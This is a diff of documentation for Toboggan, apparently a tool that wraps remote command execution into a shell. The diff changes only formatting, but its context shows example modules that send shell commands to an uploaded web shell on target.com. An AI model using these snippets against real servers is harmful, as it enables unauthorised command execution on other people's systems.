@@ -80,8 +80,7 @@ This is the primary way to use Toboggan. A module is a plain Python script that 
 Your module must expose exactly this function:
 
 ```python
-def execute(command: str, timeout: float) -> str:
-    ...
+def execute(command: str, timeout: float) -> str: ...
 ```
 
 Toboggan passes every shell command through it and expects back the clean text output, as if the command ran locally. Nothing else is required: no class, no config file, no registration.
@@ -94,6 +93,7 @@ Toboggan passes every shell command through it and expects back the clean text o
 import httpx
 
 URL = "http://target.com/uploads/shell.php"
+
 
 def execute(command: str, timeout: float) -> str:
     r = httpx.post(URL, data={"cmd": command}, timeout=timeout, verify=False)
@@ -109,6 +109,7 @@ import httpx
 import re
 
 BASE = "http://target.com"
+
 
 def execute(command: str, timeout: float) -> str:
     client = httpx.Client(base_url=BASE, verify=False, timeout=timeout)
@@ -177,6 +178,7 @@ A Python script with an `execute()` function that sends a command to the target 
 ```python
 # exploit.py
 import httpx
+
 
 def execute(command: str, timeout: float) -> str:
     r = httpx.post("http://target.com/shell.php", data={"cmd": command}, timeout=timeout)
